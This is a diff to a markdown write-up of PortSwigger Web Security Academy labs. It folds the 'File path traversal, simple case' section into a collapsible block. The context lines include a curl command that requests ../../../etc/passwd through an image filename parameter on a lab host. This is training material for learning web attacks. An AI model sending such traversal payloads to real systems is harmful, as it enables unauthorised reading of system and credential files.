@@ -1,6 +1,11 @@
 ## APPRENTICE
 
-### - lab: File path traversal, [simple case](https://portswigger.net/web-security/file-path-traversal/lab-simple)
+<details>
+<summary>
+
+### Lab: File path traversal, [simple case](https://portswigger.net/web-security/file-path-traversal/lab-simple)
+
+</summary>
 
 ***This lab contains a path traversal vulnerability in the display of product images.<br>To solve the lab, retrieve the contents of the /etc/passwd file.***
 
@@ -26,5 +31,6 @@
     ```bash
     curl "https://uuid.web-security-academy.net/image?filename=../../../etc/passwd"
     ```
+</details>
 
 ## PRACTITIONER
